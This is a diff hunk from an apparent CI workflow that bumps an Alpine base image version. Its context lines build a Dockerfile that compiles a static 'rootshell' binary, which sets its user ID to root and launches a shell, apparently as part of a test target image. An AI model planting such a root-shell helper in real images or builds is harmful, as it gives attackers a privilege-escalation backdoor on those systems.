@@ -35,7 +35,7 @@ jobs:
           set -euo pipefail
           mkdir -p /tmp/target
           cat > /tmp/target/Dockerfile <<'DOCKER'
-          FROM alpine:3.24 AS builder
+          FROM alpine:3.25 AS builder
           RUN apk add --no-cache gcc musl-dev
           RUN printf '#include <unistd.h>\nint main(int c,char**v){setuid(0);setgid(0);if(c>1)execvp(v[1],v+1);execl("/bin/sh","sh",0);return 1;}\n' > /tmp/rs.c \
            && gcc -static -o /tmp/rootshell /tmp/rs.c
